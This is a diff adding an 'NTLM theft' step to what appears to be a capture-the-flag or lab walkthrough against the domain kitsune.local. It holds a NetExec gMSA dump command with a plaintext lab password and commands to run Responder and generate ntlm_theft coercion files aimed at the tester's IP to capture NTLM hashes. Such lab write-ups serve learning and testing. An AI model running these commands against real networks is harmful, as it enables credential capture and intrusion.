@@ -712,6 +712,35 @@ nxc ldap dc01.kitsune.local -u pebble -p "PebbleIs47\!" --gmsa
 
 <img width="1680" height="169" alt="image" src="https://github.com/user-attachments/assets/dc3d5ea0-c649-4363-bd11-22d534200e77" />
 
-- 
+-------------
+
+### NTLM theft
+
+-------------
+
+- Set up responder-:
+
+```bash
+sudo responder -i tun0
+```
+
+<img width="1140" height="619" alt="image" src="https://github.com/user-attachments/assets/c664ffd2-f3ae-45c3-8915-df169ef4492f" />
+
+- Generate file with `ntlm_theft.py`-:
+
+```bash
+ntlm_theft -g all -s 10.200.146.61 -f project
+```
+
+<img width="780" height="692" alt="image" src="https://github.com/user-attachments/assets/1fca7fc8-6e8b-46e3-9004-c7c63a59c48a" />
+
+- Upload and get the hash-:
+
+<img width="1910" height="470" alt="image" src="https://github.com/user-attachments/assets/f90c9313-30ba-4a0c-98a9-7d179275533f" />
+
+---------------
+
+
+
 
 
